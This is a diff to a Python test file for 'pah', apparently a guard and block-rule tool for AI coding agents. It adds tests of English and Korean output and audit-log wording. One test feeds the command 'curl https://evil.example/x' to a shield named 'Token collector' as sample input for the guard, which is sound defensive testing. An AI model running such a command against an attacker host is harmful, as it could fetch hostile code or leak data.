@@ -8,6 +8,7 @@ import contextlib
 import io
 import json
 import os
+import re
 import shutil
 import sys
 import tempfile
@@ -19,8 +20,9 @@ from unittest import mock
 ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT))
 os.environ.setdefault("PAH_HOME", tempfile.mkdtemp(prefix="pah-test-home-"))
+os.environ["PAH_LANG"] = "en"  # the words these tests look for, whatever the person who runs them speaks
 
-from pah import cli, guard, ledger, shields  # noqa: E402
+from pah import cli, guard, lang, ledger, shields  # noqa: E402
 from pah.shields import ShieldError  # noqa: E402
 
 NOW = datetime(2026, 11, 24, 12, 0, tzinfo=timezone.utc)
@@ -435,6 +437,32 @@ class CliTest(TempHome):
         self.assertIn("S-test", out)
         self.assertEqual(shields.hits(), [])
 
+    def test_the_screens_in_the_readers_language_and_time(self):
+        self.shield({"host": ["evil.example"]}, id="S-watch", title="Token collector")
+        self.assertEqual(self.command("curl https://evil.example/x").action, "defer")
+        self.addCleanup(lang.speak, "en")
+        wanted = {"en": {("shield", "list"): (r" WATCHES   S-watch  Token collector  until 20\d\d-\d\d-\d\d \d\d:\d\d  1 match\n    would stop  host  evil\.example\n", r"pah shield enforce <id>"),
+                         ("shield", "report"): (r" WATCHES   S-watch  1 match  1 of them the guard alone would have let through\n    20\S+ \d\d:\d\d  the guard alone let it through  curl ",),
+                         ("log",): (r"\n?    1  20\S+ \d\d:\d\d  shield added  +S-watch, watches, would stop, until 20\d\d-\d\d-\d\d \d\d:\d\d\n",)},
+                  "ko": {("shield", "list"): (r" 지켜봄   S-watch  Token collector  20\S+ \d\d:\d\d까지  1번 걸림\n    켜면 막음  host  evil\.example\n",),
+                         ("shield", "report"): (r" 지켜봄   S-watch  1번 걸림  그중 1번은 가드만으로는 지나갔을 것\n    20\S+ \d\d:\d\d  가드만으로는 지나감  curl ",),
+                         ("log",): (r"    1  20\S+ \d\d:\d\d  차단 규칙 추가  +S-watch, 지켜봄, 켜면 막음, 20\S+ \d\d:\d\d까지\n",)}}
+        for name, screens in wanted.items():
+            for argv, patterns in screens.items():
+                code, out = self.run_cli("--lang", name, *argv)
+                self.assertEqual(code, 0, out)
+                for pattern in patterns:
+                    self.assertRegex(out, pattern)
+
+    def test_every_change_that_is_logged_has_words(self):
+        written = set()
+        for source in (ROOT / "pah").glob("*.py"):
+            written |= set(re.findall(r"(?:\b_log|\brecord)\(\"([a-z]+(?:-[a-z]+)*)\"", source.read_text(encoding="utf-8")))
+        self.assertGreater(len(written), 15)
+        for action in written | {"watch-init", "watch-accept", "gate-install", "gate-uninstall"}:
+            self.assertNotEqual(cli._logged(action), action)
+        self.assertEqual(cli._logged("hooks-install"), "hooks-install")  # by another hand
+
     def test_log_verify_fails_after_a_hand_edit(self):
         self.shield({"host": ["evil.example"]})
         lines = ledger.path().read_text(encoding="utf-8").splitlines()
@@ -504,10 +532,26 @@ class CliTest(TempHome):
     def test_a_trusted_key_is_shown_without_its_digits(self):
         ledger.record("key-trust", id="ab" * 8, name="team", public="cd" * 32)
         out = self.run_cli("log")[1]
-        self.assertIn("name=team", out)
+        self.assertIn("  abababababababab, team\n", out)
         self.assertNotIn("cdcdcd", out)
         self.forged(detail={"sha": "/work/not-mine"})  # no hash: whoever wrote it does not get it left out
         self.assertIn("/work/not-mine", self.run_cli("log")[1])
+
+    def test_the_details_of_a_change_in_words(self):
+        """What pah notes itself reads like a sentence. What it never writes stands there as whoever added the entry wrote it."""
+        self.addCleanup(lang.speak, "en")
+        for detail, en, ko in (
+                ({"id": "S-1", "sha": "ab" * 32, "mode": "enforce", "action": "deny", "source": "local", "replaced": True}, "S-1, on, stops, in place of an earlier one", "S-1, 켜짐, 막음, 전의 것 대신"),
+                ({"id": "S-1", "mode": "monitor"}, "S-1, watches", "S-1, 지켜봄"),
+                ({"mode": "monitor", "action": "ask"}, "watches, would ask first", "지켜봄, 켜면 물어봄"),
+                ({"agents": ["claude", "codex"], "skills": True, "mcp": False, "hooks": True, "files": ["/h/a.json"]}, "claude, codex, with the skills, /h/a.json", "claude, codex, 스킬도, /h/a.json"),
+                ({"agents": ["claude"], "skills": False, "mcp": True, "hooks": False}, "claude, with the MCP server, without the hooks", "claude, MCP 서버도, 훅 없이"),
+                ({"files": 1, "folders": 16}, "1 file, 16 folders", "파일 1개, 폴더 16개"),
+                ({"mode": "off", "action": "deny", "source": "elsewhere", "expires": "never", "files": [1], "note": True}, *["mode=off, action=deny, source=elsewhere, expires=never, files=[1], note=True"] * 2),
+                ({"path": "", "replaced": 0, "folders": True}, *["path=, replaced=0, folders=True"] * 2)):
+            for language, said in (("en", en), ("ko", ko)):
+                lang.speak(language)
+                self.assertEqual(cli._log_details(detail), said)
 
     def test_trusting_a_project_is_logged(self):
         project = self.home / "proj"
